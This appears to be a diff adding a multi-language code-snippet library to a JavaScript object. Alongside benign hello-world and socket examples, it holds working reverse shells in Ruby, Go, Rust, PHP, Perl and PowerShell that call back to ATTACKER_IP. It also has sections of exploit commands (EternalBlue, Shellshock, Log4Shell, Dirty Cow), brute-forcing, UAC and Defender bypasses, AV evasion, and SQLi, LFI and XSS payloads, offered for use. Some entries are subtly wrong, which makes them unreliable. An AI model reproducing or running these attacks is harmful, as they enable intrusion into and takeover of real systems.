+        'ruby_socket': { lang:'Ruby', title:'🌐 TCP Server', desc:'TCPServer.', code:`require 'socket'\nserver=TCPServer.new(1234)\nclient=server.accept\nputs client.gets\nclient.close` },
+        'ruby_reverse_shell': { lang:'Ruby', title:'💀 Reverse Shell', desc:'Connect back.', code:`require 'socket'\nTCPSocket.open('ATTACKER_IP',4444) do |s|\n while cmd=s.gets\n   puts ` + '`' + `#{cmd}` + '`' + `\n end\nend` },
+        'ruby_web': { lang:'Ruby', title:'🌐 Web Server (Sinatra)', desc:'Simple Sinatra app.', code:`require 'sinatra'\nget '/' do\n 'Hello, World!'\nend` },
+        'ruby_rails': { lang:'Ruby', title:'🚂 Rails Controller', desc:'Basic controller.', code:`class HelloController < ApplicationController\n def index\n  render plain: "Hello, World!"\n end\nend` },
+
+        // ---------- GO (5) ----------
+        'go_hello': { lang:'Go', title:'🐹 Hello', desc:'fmt.Println.', code:`package main\nimport "fmt"\nfunc main(){\n fmt.Println("Hello, World!")\n}` },
+        'go_socket': { lang:'Go', title:'🌐 TCP Server', desc:'net.Listen.', code:`package main\nimport ("net";"fmt";"bufio")\nfunc main(){\n ln,_:=net.Listen("tcp",":1234")\n conn,_:=ln.Accept()\n msg,_:=bufio.NewReader(conn).ReadString('\\n')\n fmt.Print(msg)\n conn.Close()\n}` },
+        'go_reverse_shell': { lang:'Go', title:'💀 Reverse Shell', desc:'exec.Command.', code:`package main\nimport ("net";"os/exec")\nfunc main(){\n conn,_:=net.Dial("tcp","ATTACKER_IP:4444")\n cmd:=exec.Command("/bin/sh")\n cmd.Stdin=conn; cmd.Stdout=conn; cmd.Stderr=conn\n cmd.Run()\n}` },
+        'go_web': { lang:'Go', title:'🌐 Web Server', desc:'http.HandleFunc.', code:`package main\nimport ("net/http")\nfunc main(){\n http.HandleFunc("/", func(w http.ResponseWriter, r *http.Request){ w.Write([]byte("Hello")) })\n http.ListenAndServe(":8080",nil)\n}` },
+        'go_goroutine': { lang:'Go', title:'🧵 Goroutine', desc:'Concurrent execution.', code:`package main\nimport ("fmt";"time")\nfunc say(s string){ for i:=0;i<3;i++{ fmt.Println(s); time.Sleep(100*time.Millisecond) } }\nfunc main(){ go say("hello"); say("world") }` },
+
+        // ---------- RUST (5) ----------
+        'rust_hello': { lang:'Rust', title:'🦀 Hello', desc:'println!', code:`fn main(){\n println!("Hello, World!");\n}` },
+        'rust_socket': { lang:'Rust', title:'🌐 TCP Server', desc:'std::net.', code:`use std::net::{TcpListener,TcpStream};\nuse std::io::{Read,Write};\nfn main(){\n let listener=TcpListener::bind("127.0.0.1:1234").unwrap();\n for stream in listener.incoming(){\n  let mut stream=stream.unwrap();\n  let mut buf=[0;1024];\n  stream.read(&mut buf).unwrap();\n  println!("{}", String::from_utf8_lossy(&buf));\n }\n}` },
+        'rust_reverse_shell': { lang:'Rust', title:'💀 Reverse Shell', desc:'Connect back.', code:`use std::net::TcpStream;\nuse std::os::unix::io::{AsRawFd,FromRawFd};\nuse std::process::{Command,Stdio};\nfn main(){\n let stream=TcpStream::connect("ATTACKER_IP:4444").unwrap();\n let fd=stream.as_raw_fd();\n Command::new("/bin/sh")\n  .arg("-i")\n  .stdin(unsafe{Stdio::from_raw_fd(fd)})\n  .stdout(unsafe{Stdio::from_raw_fd(fd)})\n  .stderr(unsafe{Stdio::from_raw_fd(fd)})\n  .status().unwrap();\n}` },
+        'rust_file_io': { lang:'Rust', title:'📁 File I/O', desc:'std::fs.', code:`use std::fs;\nfn main(){\n fs::write("file.txt","Hello").unwrap();\n let content=fs::read_to_string("file.txt").unwrap();\n println!("{}",content);\n}` },
+        'rust_ownership': { lang:'Rust', title:'📦 Ownership', desc:'Borrowing example.', code:`fn main(){\n let s1=String::from("hello");\n let s2=&s1; // borrow\n println!("{}", s2);\n}` },
+
+        // ---------- PHP (6) ----------
+        'php_hello': { lang:'PHP', title:'🐘 Hello', desc:'echo.', code:`<?php\necho "Hello, World!";\n?>` },
+        'php_socket': { lang:'PHP', title:'🌐 TCP Server', desc:'socket_create.', code:`<?php\n$s=socket_create(AF_INET,SOCK_STREAM,SOL_TCP);\nsocket_bind($s,"0.0.0.0",1234);\nsocket_listen($s,1);\n$c=socket_accept($s);\n$buf=socket_read($c,1024);\necho $buf;\nsocket_close($c);\nsocket_close($s);\n?>` },
+        'php_reverse_shell': { lang:'PHP', title:'💀 Reverse Shell', desc:'fsockopen.', code:`<?php\n$s=fsockopen("ATTACKER_IP",4444);\nwhile(!feof($s)){\n $cmd=fgets($s,1024);\n $output=shell_exec($cmd);\n fwrite($s,$output);\n}\n?>` },
+        'php_file_upload': { lang:'PHP', title:'📤 File Upload', desc:'Upload handler.', code:`<?php\nif($_FILES){ move_uploaded_file($_FILES['file']['tmp_name'], "uploads/".$_FILES['file']['name']); }\n?>\n<form method="POST" enctype="multipart/form-data">\n<input type="file" name="file">\n<button>Upload</button>\n</form>` },
+        'php_mysql': { lang:'PHP', title:'📊 MySQL Connection', desc:'mysqli example.', code:`<?php\n$conn=new mysqli("localhost","root","","test");\n$result=$conn->query("SELECT * FROM users");\nwhile($row=$result->fetch_assoc()){ echo $row['name']."\\n"; }\n$conn->close();\n?>` },
+        'php_laravel': { lang:'PHP', title:'🌱 Laravel Route', desc:'Basic route.', code:`Route::get('/', function(){ return view('welcome'); });` },
+
+        // ---------- PERL (4) ----------
+        'perl_hello': { lang:'Perl', title:'🐪 Hello', desc:'print.', code:`print "Hello, World!\\n";` },
+        'perl_socket': { lang:'Perl', title:'🌐 TCP Client', desc:'IO::Socket::INET.', code:`use IO::Socket::INET;\nmy $s=IO::Socket::INET->new(PeerAddr=>'127.0.0.1:1234');\nprint $s "Hello";\nclose($s);` },
+        'perl_reverse_shell': { lang:'Perl', title:'💀 Reverse Shell', desc:'One-liner.', code:`perl -e 'use Socket;$i="ATTACKER_IP";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'` },
+        'perl_regex': { lang:'Perl', title:'🔍 Regex', desc:'Pattern matching.', code:`$str="hello world";\nif($str=~/(world)/){ print "Found $1"; }` },
+
+        // ---------- SWIFT (3) ----------
+        'swift_hello': { lang:'Swift', title:'🍎 Hello', desc:'print.', code:`print("Hello, World!")` },
+        'swift_socket': { lang:'Swift', title:'🌐 TCP Client', desc:'Foundation.', code:`import Foundation\nlet sock=Socket()\nsock.connect(host:"127.0.0.1", port:1234)\nsock.write("Hello")\nlet data=sock.read()\nprint(String(data:data, encoding:.utf8)!)` },
+        'swift_ios': { lang:'Swift', title:'📱 iOS App', desc:'UIViewController.', code:`import UIKit\nclass ViewController: UIViewController {\n override func viewDidLoad() {\n  super.viewDidLoad()\n  view.backgroundColor = .red\n }\n}` },
+
+        // ---------- KOTLIN (3) ----------
+        'kotlin_hello': { lang:'Kotlin', title:'📱 Hello', desc:'println.', code:`fun main(){\n println("Hello, World!")\n}` },
+        'kotlin_socket': { lang:'Kotlin', title:'🌐 TCP Client', desc:'java.net.Socket.', code:`import java.net.Socket\nfun main(){\n val s=Socket("127.0.0.1",1234)\n s.getOutputStream().write("Hello".toByteArray())\n s.close()\n}` },
+        'kotlin_android': { lang:'Kotlin', title:'📱 Android Activity', desc:'Simple activity.', code:`class MainActivity : AppCompatActivity() {\n override fun onCreate(savedInstanceState: Bundle?) {\n  super.onCreate(savedInstanceState)\n  setContentView(R.layout.activity_main)\n }\n}` },
+
+        // ---------- TYPESCRIPT (3) ----------
+        'ts_hello': { lang:'TypeScript', title:'📘 Hello', desc:'console.log.', code:`console.log("Hello, World!");` },
+        'ts_socket': { lang:'TypeScript', title:'🌐 TCP Client (Node)', desc:'net module.', code:`import * as net from 'net';\nconst client=net.connect(1234,'127.0.0.1',()=>{\n client.write('Hello');\n});` },
+        'ts_react': { lang:'TypeScript', title:'⚛️ React Component', desc:'Functional component.', code:`import React from 'react';\nconst App: React.FC = () => <div>Hello</div>;\nexport default App;` },
+
+        // ---------- DART (3) ----------
+        'dart_hello': { lang:'Dart', title:'🎯 Hello', desc:'print.', code:`void main(){\n print('Hello, World!');\n}` },
+        'dart_socket': { lang:'Dart', title:'🌐 TCP Client', desc:'dart:io.', code:`import 'dart:io';\nvoid main() async{\n var s=await Socket.connect('127.0.0.1',1234);\n s.add('Hello'.codeUnits);\n await s.close();\n}` },
+        'dart_flutter': { lang:'Dart', title:'📱 Flutter Widget', desc:'Hello world app.', code:`import 'package:flutter/material.dart';\nvoid main()=>runApp(MaterialApp(home:Text('Hello')));` },
+
+        // ---------- R (4) ----------
+        'r_hello': { lang:'R', title:'📊 Hello', desc:'print.', code:`print("Hello, World!")` },
+        'r_file_io': { lang:'R', title:'📁 File I/O', desc:'readLines/writeLines.', code:`writeLines("Hello","file.txt")\ncontent<-readLines("file.txt")\nprint(content)` },
+        'r_stats': { lang:'R', title:'📈 Basic Stats', desc:'mean, sd.', code:`data<-c(1,2,3,4,5); mean(data); sd(data);` },
+        'r_plot': { lang:'R', title:'📊 Plotting', desc:'simple plot.', code:`x<-1:10; y<-x^2; plot(x,y)` },
+
+        // ---------- LUA (3) ----------
+        'lua_hello': { lang:'Lua', title:'🌙 Hello', desc:'print.', code:`print("Hello, World!")` },
+        'lua_socket': { lang:'Lua', title:'🌐 TCP Socket (LuaSocket)', desc:'socket.tcp.', code:`socket = require("socket")\nclient = socket.tcp()\nclient:connect("127.0.0.1",1234)\nclient:send("Hello")\nclient:close()` },
+        'lua_script': { lang:'Lua', title:'📜 Lua Script', desc:'Function example.', code:`function hello(name) return "Hello "..name end\nprint(hello("World"))` },
+
+        // ---------- HASKELL (3) ----------
+        'haskell_hello': { lang:'Haskell', title:'λ Hello', desc:'putStrLn.', code:`main = putStrLn "Hello, World!"` },
+        'haskell_file': { lang:'Haskell', title:'📁 File I/O', desc:'readFile/writeFile.', code:`main = do\n writeFile "file.txt" "Hello"\n content <- readFile "file.txt"\n putStrLn content` },
+        'haskell_functional': { lang:'Haskell', title:'🧩 Functional', desc:'Map and filter.', code:`let nums=[1,2,3,4];\nmap (*2) nums;\nfilter even nums;` },
+
+        // ---------- ASSEMBLY (3) ----------
+        'asm_hello': { lang:'Assembly', title:'⚙️ Hello (x86)', desc:'Linux syscall.', code:`section .data\n msg db 'Hello',0xa\n len equ $ - msg\nsection .text\n global _start\n_start:\n mov eax,4\n mov ebx,1\n mov ecx,msg\n mov edx,len\n int 0x80\n mov eax,1\n int 0x80` },
+        'asm_socket': { lang:'Assembly', title:'🌐 Socket (x86)', desc:'sys_socketcall.', code:`; Complex – use Python/C instead` },
+        'asm_x86': { lang:'Assembly', title:'⚙️ x86 Add', desc:'Add two numbers.', code:`mov eax,5\nadd eax,3` },
+
+        // ---------- MATLAB (3) ----------
+        'matlab_hello': { lang:'MATLAB', title:'📐 Hello', desc:'disp.', code:`disp('Hello, World!')` },
+        'matlab_math': { lang:'MATLAB', title:'🔢 Math', desc:'Matrix operations.', code:`A=[1 2;3 4]; B=A*A; disp(B);` },
+        'matlab_plot': { lang:'MATLAB', title:'📈 Plot', desc:'Simple plot.', code:`x=0:0.1:10; y=sin(x); plot(x,y);` },
+
+        // ---------- POWERSHELL (3) ----------
+        'ps_hello': { lang:'PowerShell', title:'🪟 Hello', desc:'Write-Host.', code:`Write-Host "Hello, World!"` },
+        'ps_reverse_shell': { lang:'PowerShell', title:'💀 Reverse Shell (PS)', desc:'One-liner.', code:`$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()` },
+        'ps_admin': { lang:'PowerShell', title:'🪟 Admin Check', desc:'Check if admin.', code:`if ([Security.Principal.WindowsPrincipal]::new([Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { "Admin" }` },
+
+        // ---------- SCALA (3) ----------
+        'scala_hello': { lang:'Scala', title:'📦 Hello', desc:'println.', code:`object Hello {\n def main(args: Array[String]) = println("Hello, World!")\n}` },
+        'scala_socket': { lang:'Scala', title:'🌐 TCP Socket', desc:'java.net.Socket.', code:`import java.net._\nobject Client {\n def main(args: Array[String]) = {\n  val s = new Socket("127.0.0.1",1234)\n  s.getOutputStream.write("Hello".getBytes)\n  s.close()\n }\n}` },
+        'scala_akka': { lang:'Scala', title:'⚡ Akka Actor', desc:'Simple actor.', code:`import akka.actor._\nclass HelloActor extends Actor{ def receive = { case "hello" => sender() ! "world" } }` },
+
+        // ---------- GROOVY (3) ----------
+        'groovy_hello': { lang:'Groovy', title:'🍵 Hello', desc:'println.', code:`println "Hello, World!"` },
+        'groovy_socket': { lang:'Groovy', title:'🌐 TCP Socket', desc:'java.net.Socket.', code:`new Socket("127.0.0.1",1234).withCloseable{\n it.getOutputStream().write("Hello".getBytes())\n}` },
+        'groovy_grails': { lang:'Groovy', title:'🌱 Grails Controller', desc:'Simple controller.', code:`class HelloController {\n def index() { render "Hello" }\n}` },
+
+        // ---------- JULIA (3) ----------
+        'julia_hello': { lang:'Julia', title:'🔬 Hello', desc:'println.', code:`println("Hello, World!")` },
+        'julia_socket': { lang:'Julia', title:'🌐 TCP Socket', desc:'Sockets.', code:`using Sockets\ns = connect(1234,"127.0.0.1")\nwrite(s, "Hello")\nclose(s)` },
+        'julia_math': { lang:'Julia', title:'🔢 Math', desc:'Linear algebra.', code:`A=[1 2;3 4]; B=A^2; println(B)` },
+
+        // ---------- ZIG (2) ----------
+        'zig_hello': { lang:'Zig', title:'⚡ Hello', desc:'std.debug.print.', code:`const std = @import("std");\npub fn main() !void {\n try std.debug.print("Hello, World!\\n", .{});\n}` },
+        'zig_socket': { lang:'Zig', title:'🌐 TCP Socket', desc:'std.net.', code:`const std=@import("std");\npub fn main() !void {\n const socket = try std.net.tcpConnectToHost(std.heap.page_allocator, "127.0.0.1", 1234);\n defer socket.close();\n _ = try socket.write("Hello");\n}` },
+
+        // ---------- CRYSTAL (2) ----------
+        'crystal_hello': { lang:'Crystal', title:'💎 Hello', desc:'puts.', code:`puts "Hello, World!"` },
+        'crystal_socket': { lang:'Crystal', title:'🌐 TCP Socket', desc:'TCPSocket.', code:`require "socket"\ns = TCPSocket.new("127.0.0.1",1234)\ns << "Hello"\ns.close` },
+
+        // ---------- NIM (3) ----------
+        'nim_hello': { lang:'Nim', title:'🧪 Hello', desc:'echo.', code:`echo "Hello, World!"` },
+        'nim_socket': { lang:'Nim', title:'🌐 TCP Socket', desc:'net module.', code:`import net\nvar s = newSocket()\nconnect(s, "127.0.0.1", Port(1234))\nsend(s, "Hello")\nclose(s)` },
+        'nim_script': { lang:'Nim', title:'📜 Nim Script', desc:'Function.', code:`proc hello(name: string): string = "Hello " & name\necho hello("World")` },
+
+        // ---------- V (2) ----------
+        'v_hello': { lang:'V', title:'📐 Hello', desc:'println.', code:`fn main(){\n println("Hello, World!")\n}` },
+        'v_socket': { lang:'V', title:'🌐 TCP Socket', desc:'net.', code:`import net\nfn main(){\n mut s := net.dial_tcp("127.0.0.1:1234") or { return }\n s.write("Hello")\n s.close()\n}` },
+
+        // ---------- ELIXIR (3) ----------
+        'elixir_hello': { lang:'Elixir', title:'🧪 Hello', desc:'IO.puts.', code:`IO.puts("Hello, World!")` },
+        'elixir_socket': { lang:'Elixir', title:'🌐 TCP Socket', desc:':gen_tcp.', code:`{:ok, s} = :gen_tcp.connect('127.0.0.1', 1234, []);\n:gen_tcp.send(s, "Hello");\n:gen_tcp.close(s)` },
+        'elixir_phoenix': { lang:'Elixir', title:'🔥 Phoenix Controller', desc:'Simple controller.', code:`defmodule HelloWeb.PageController do\n use Phoenix.Controller\n def index(conn, _params) do\n  text(conn, "Hello")\n end\nend` },
+
+        // ---------- CLOJURE (2) ----------
+        'clojure_hello': { lang:'Clojure', title:'☕ Hello', desc:'println.', code:`(println "Hello, World!")` },
+        'clojure_socket': { lang:'Clojure', title:'🌐 TCP Socket', desc:'java.net.Socket.', code:`(import java.net.Socket)\n(def s (new Socket "127.0.0.1" 1234))\n(.getOutputStream s) (write "Hello")\n(.close s)` },
+
+        // ---------- F# (2) ----------
+        'fsharp_hello': { lang:'F#', title:'⚡ F# Hello', desc:'printfn.', code:`printfn "Hello, World!"` },
+        'fsharp_socket': { lang:'F#', title:'🌐 TCP Socket', desc:'System.Net.Sockets.', code:`open System.Net.Sockets\nlet s=new TcpClient("127.0.0.1",1234)\ns.GetStream().Write("Hello"B,0,5)\ns.Close()` },
+
+        // ---------- OCAML (2) ----------
+        'ocaml_hello': { lang:'OCaml', title:'🐫 OCaml Hello', desc:'print_string.', code:`print_string "Hello, World!\\n"` },
+        'ocaml_socket': { lang:'OCaml', title:'🌐 TCP Socket', desc:'Unix socket.', code:`let s = Unix.socket Unix.PF_INET Unix.SOCK_STREAM 0; let addr = Unix.ADDR_INET (Unix.inet_addr_of_string "127.0.0.1", 1234); Unix.connect s addr; ignore (Unix.send s "Hello" 0 5 [])` },
+
+        // ---------- ERLANG (2) ----------
+        'erlang_hello': { lang:'Erlang', title:'🔵 Erlang Hello', desc:'io:format.', code:`-module(hello).\n-export([start/0]).\nstart() -> io:format("Hello, World!~n").` },
+        'erlang_socket': { lang:'Erlang', title:'🌐 TCP Socket', desc:'gen_tcp.', code:`{ok, Sock} = gen_tcp:connect("127.0.0.1", 1234, []), gen_tcp:send(Sock, "Hello"), gen_tcp:close(Sock).` },
+
+        // ---------- LISP (2) ----------
+        'lisp_hello': { lang:'Lisp', title:'🌀 Lisp Hello', desc:'format.', code:`(format t "Hello, World!~%")` },
+        'lisp_socket': { lang:'Lisp', title:'🌐 TCP Socket', desc:'usocket.', code:`(usocket:socket-connect "127.0.0.1" 1234)` },
+
+        // ---------- PROLOG (2) ----------
+        'prolog_hello': { lang:'Prolog', title:'📜 Prolog Hello', desc:'write.', code:`:- write('Hello, World!').` },
+        'prolog_family': { lang:'Prolog', title:'👪 Family', desc:'Facts and rules.', code:`parent(john, mary). parent(mary, ann).\ngrandparent(X,Y) :- parent(X,Z), parent(Z,Y).` },
+
+        // ---------- FORTRAN (2) ----------
+        'fortran_hello': { lang:'Fortran', title:'📐 Fortran Hello', desc:'print.', code:`program hello\n print *, "Hello, World!"\nend program` },
+        'fortran_math': { lang:'Fortran', title:'🔢 Math', desc:'Simple calculation.', code:`program math\n integer :: a=5, b=3\n print *, a+b\nend program` },
+
+        // ---------- COBOL (2) ----------
+        'cobol_hello': { lang:'COBOL', title:'📋 COBOL Hello', desc:'DISPLAY.', code:`IDENTIFICATION DIVISION.\nPROGRAM-ID. HELLO.\nPROCEDURE DIVISION.\n DISPLAY 'Hello, World!'\n STOP RUN.` },
+        'cobol_file': { lang:'COBOL', title:'📁 COBOL File I/O', desc:'Read/write.', code:`IDENTIFICATION DIVISION.\nPROGRAM-ID. FILEIO.\nENVIRONMENT DIVISION.\nINPUT-OUTPUT SECTION.\nFILE-CONTROL.\n SELECT MYFILE ASSIGN TO "data.txt".` },
+
+        // ---------- ADA (2) ----------
+        'ada_hello': { lang:'Ada', title:'🔹 Ada Hello', desc:'Put_Line.', code:`with Ada.Text_IO; use Ada.Text_IO;\nprocedure Hello is\nbegin\n Put_Line("Hello, World!");\nend Hello;` },
+        'ada_socket': { lang:'Ada', title:'🌐 TCP Socket', desc:'GNAT.Sockets.', code:`with GNAT.Sockets; use GNAT.Sockets;\nprocedure Client is\n Socket: Socket_Type;\nbegin\n Create_Socket(Socket);\n Connect(Socket, ...);` },
+
+        // ---------- D (2) ----------
+        'd_hello': { lang:'D', title:'📐 D Hello', desc:'writeln.', code:`import std.stdio;\nvoid main(){\n writeln("Hello, World!");\n}` },
+        'd_socket': { lang:'D', title:'🌐 TCP Socket', desc:'std.socket.', code:`import std.socket;\nauto sock = new Socket(AddressFamily.INET, SocketType.STREAM);\nsock.connect(new InternetAddress("127.0.0.1", 1234));\nsock.send("Hello".representation);` },
+
+        // ---------- VALA (2) ----------
+        'vala_hello': { lang:'Vala', title:'📐 Vala Hello', desc:'print.', code:`void main(){ stdout.printf("Hello, World!\\n"); }` },
+        'vala_socket': { lang:'Vala', title:'🌐 TCP Socket', desc:'GLib.Socket.', code:`var client = new SocketClient(); var conn = client.connect("127.0.0.1", 1234); conn.output_stream.write("Hello".data);` },
+
+        // ---------- OBJECTIVE-C (2) ----------
+        'objc_hello': { lang:'Objective-C', title:'🍎 Objective-C Hello', desc:'NSLog.', code:`#import <Foundation/Foundation.h>\nint main(){ @autoreleasepool{ NSLog(@"Hello, World!"); } return 0; }` },
+        'objc_socket': { lang:'Objective-C', title:'🌐 TCP Socket', desc:'NSStream.', code:`CFStreamCreatePairWithSocketToHost(kCFAllocatorDefault, CFSTR("127.0.0.1"), 1234, &readStream, &writeStream);\nCFWriteStreamWrite(writeStream, (const UInt8*)"Hello", 5);` },
+
+        // ---------- HACKING (15) ----------
+        'hack_eternalblue': { lang:'Exploit', title:'💣 EternalBlue (MS17-010)', desc:'Windows SMB exploit.', code:`msfconsole\nuse exploit/windows/smb/ms17_010_eternalblue\nset RHOSTS 192.168.1.100\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST 10.0.0.5\nexploit` },
+        'hack_dirtycow': { lang:'Exploit', title:'🐄 Dirty Cow (CVE-2016-5195)', desc:'Linux privilege escalation.', code:`wget https://raw.githubusercontent.com/firefart/dirtycow/master/dirty.c\ngcc -pthread dirty.c -o dirty -lcrypt\n./dirty newpassword\nsu root # with newpassword` },
+        'hack_wifi': { lang:'Exploit', title:'📡 WiFi WPA2 Handshake', desc:'Capture and crack.', code:`airmon-ng start wlan0\nairodump-ng wlan0mon\nairodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon\naireplay-ng -0 5 -a AA:BB:CC:DD:EE:FF wlan0mon\naircrack-ng -w rockyou.txt capture-01.cap` },
+        'hack_arp': { lang:'Exploit', title:'🔀 ARP Spoofing (Python)', desc:'MITM with scapy.', code:`from scapy.all import *\nimport time\ndef spoof(target, spoof_ip):\n    pkt = ARP(op=2, pdst=target, hwdst=ether(target).src, psrc=spoof_ip)\n    send(pkt, verbose=0)\nvictim="192.168.1.10"; gateway="192.168.1.1"\nwhile True:\n    spoof(victim, gateway); spoof(gateway, victim)\n    time.sleep(2)` },
+        'hack_shellshock': { lang:'Exploit', title:'💥 Shellshock (CVE-2014-6271)', desc:'Bash bug exploit.', code:`curl -H "User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1" http://target.com/cgi-bin/vulnerable.cgi` },
+        'hack_heartbleed': { lang:'Exploit', title:'❤️ Heartbleed (CVE-2014-0160)', desc:'OpenSSL memory leak.', code:`# Use Heartbleed test tool:\n# https://github.com/robertdavidgraham/heartbleeder\nheartbleeder -p 443 target.com` },
+        'hack_smb': { lang:'Exploit', title:'🖥️ SMB Share Enumeration', desc:'List SMB shares.', code:`smbclient -L //192.168.1.100 -N` },
+        'hack_rdp': { lang:'Exploit', title:'🔓 RDP Brute-force', desc:'hydra for RDP.', code:`hydra -l admin -P rockyou.txt rdp://192.168.1.100` },
+        'hack_ssh': { lang:'Exploit', title:'🔑 SSH Brute-force', desc:'hydra for SSH.', code:`hydra -l root -P rockyou.txt ssh://192.168.1.100` },
+        'hack_sqlmap': { lang:'Exploit', title:'🌐 SQL Injection Automation', desc:'sqlmap full dump.', code:`sqlmap -u "http://target.com/page?id=1" --dbs --batch\nsqlmap -u "http://target.com/page?id=1" -D dbname --tables\nsqlmap -u "http://target.com/page?id=1" -D dbname -T users --dump` },
+        'hack_bluekeep': { lang:'Exploit', title:'💠 BlueKeep (CVE-2019-0708)', desc:'RDP RCE.', code:`use exploit/windows/rdp/cve-2019-0708_bluekeep\nset RHOSTS 192.168.1.100\nexploit` },
+        'hack_zero_logon': { lang:'Exploit', title:'🔑 Zero Logon (CVE-2020-1472)', desc:'Netlogon elevation.', code:`use exploit/windows/rdp/cve-2020-1472_zero_logon\nset RHOSTS 192.168.1.100\nexploit` },
+        'hack_proxylogon': { lang:'Exploit', title:'💥 ProxyLogon (CVE-2021-26855)', desc:'Exchange SSRF RCE.', code:`use exploit/windows/http/exchange_proxylogon\nset RHOSTS 192.168.1.100\nexploit` },
+        'hack_log4j': { lang:'Exploit', title:'🔥 Log4Shell (CVE-2021-44228)', desc:'Log4j RCE.', code:`curl -H "User-Agent: ${jndi:ldap://ATTACKER_IP:1389/Exploit}" http://target.com` },
+        'hack_spring4shell': { lang:'Exploit', title:'🌱 Spring4Shell (CVE-2022-22965)', desc:'Spring Core RCE.', code:`# Use exploit script from github:\npython spring4shell.py -u http://target.com -c "id"` },
+        'hack_apache_struts': { lang:'Exploit', title:'💣 Apache Struts (S2-045)', desc:'Remote code execution.', code:`# Use exploit script:\npython struts2-s2-045.py http://target.com "id"` },
+
+        // ---------- BYPASS (9) ----------
+        'bypass_captcha': { lang:'Bypass', title:'🤖 CAPTCHA OCR', desc:'Tesseract.', code:`import pytesseract, cv2\nimg=cv2.imread("captcha.png")\ntext=pytesseract.image_to_string(img)\nprint(text.strip())` },
+        'bypass_uac': { lang:'Bypass', title:'🔓 UAC Bypass (fodhelper)', desc:'Registry trick.', code:`reg add "HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command" /v "" /d "C:\\evil.exe" /f\nreg add "HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command" /v "DelegateExecute" /d "" /f\nfodhelper.exe` },
+        'bypass_defender': { lang:'Bypass', title:'🛡️ Disable Windows Defender', desc:'PowerShell.', code:`Set-MpPreference -DisableRealtimeMonitoring $true` },
+        'bypass_firewall': { lang:'Bypass', title:'🔥 Firewall Bypass (chisel)', desc:'HTTP tunneling.', code:`# Server: chisel server -p 8000 --reverse\n# Client: chisel client ATTACKER_IP:8000 R:80:127.0.0.1:80` },
+        'bypass_av': { lang:'Bypass', title:'💉 AV Evasion (XOR Shellcode)', desc:'Encode shellcode.', code:`# Python encoder\nplain = b"\\xfc\\x48..."\nkey = 0xAA\nenc = bytes([b^key for b in plain])\n# C decoder: for(i=0;i<len;i++) buf[i]^=0xAA;` },
+        'bypass_sandbox': { lang:'Bypass', title:'🔓 Sandbox Escape (Python)', desc:'Break out of restricted env.', code:`# Try to import os\nimport os; os.system("whoami")` },
+        'bypass_selinux': { lang:'Bypass', title:'🔓 SELinux Disable', desc:'setenforce 0.', code:`setenforce 0` },
+        'bypass_applocker': { lang:'Bypass', title:'🔓 AppLocker Bypass (MSI)', desc:'Install MSI with elevated.', code:`msiexec /i evil.msi` },
+        'bypass_win_defender': { lang:'Bypass', title:'🛡️ Add Exclusion', desc:'Exclude folder.', code:`Add-MpPreference -ExclusionPath "C:\\tools"` },
+
+        // ---------- EXPLOITS (7) ----------
+        'exploit_eternalblue': { lang:'Exploit', title:'💣 EternalBlue Manual', desc:'Full exploit chain.', code:`# Same as hack_eternalblue` },
+        'exploit_dirtycow': { lang:'Exploit', title:'🐄 Dirty Cow Manual', desc:'Privilege escalation.', code:`# Same as hack_dirtycow` },
+        'exploit_bufferoverflow': { lang:'Exploit', title:'💥 Buffer Overflow (x86)', desc:'EIP overwrite.', code:`# Python fuzzer\nimport struct, subprocess\npayload = b"A"*64 + b"BBBB" + b"\\x90"*16 + shellcode\nsubprocess.call(["./vuln", payload])` },
+        'exploit_sqli': { lang:'Exploit', title:'🧨 SQL Injection Manual', desc:'Extract data.', code:`http://target.com/product.php?id=1 UNION SELECT 1,username,password,4 FROM users--` },
+        'exploit_lfi': { lang:'Exploit', title:'📂 LFI (Local File Inclusion)', desc:'Read files.', code:`http://target.com/page.php?file=../../../../etc/passwd\nhttp://target.com/page.php?file=php://filter/convert.base64-encode/resource=index.php` },
+        'exploit_ssti': { lang:'Exploit', title:'🧪 SSTI (Jinja2 RCE)', desc:'Server-Side Template Injection.', code:`{{7*7}}  # returns 49\n{{ config.items() }}\n{{ ''.__class__.__mro__[1].__subclasses__() }}` },
+        'exploit_xss': { lang:'Exploit', title:'💢 XSS (Cross-Site Scripting)', desc:'Steal cookies.', code:`<script>alert(document.cookie)</script>` },
+        'exploit_csrf': { lang:'Exploit', title:'🔀 CSRF (Cross-Site Request)', desc:'Change password.', code:`<img src="http://target.com/change?pwd=123">` },
+        'exploit_ssrf': { lang:'Exploit', title:'🌐 SSRF (Server-Side)', desc:'Access internal services.', code:`http://target.com/fetch?url=http://169.254.169.254/latest/meta-data/` },
+
+        // ---------- TUTORIALS (8) ----------
+        'tutorial_eternalblue': { lang:'Tutorial', title:'📘 EternalBlue Step-by-Step', desc:'Complete guide.', code:`STEP 1: Scan for SMB (nmap -p445 192.168.1.0/24)\nSTEP 2: Check vulnerability (auxiliary/scanner/smb/smb_ms17_010)\nSTEP 3: Launch exploit (msf as above)\nSTEP 4: Post-exploit (sysinfo, hashdump, etc.)` },
+        'tutorial_dirtycow': { lang:'Tutorial', title:'📘 Dirty Cow Step-by-Step', desc:'Linux privilege escalation.', code:`STEP 1: Check kernel version (uname -a)\nSTEP 2: Download exploit\nSTEP 3: Compile\nSTEP 4: Run and set new password\nSTEP 5: su root` },
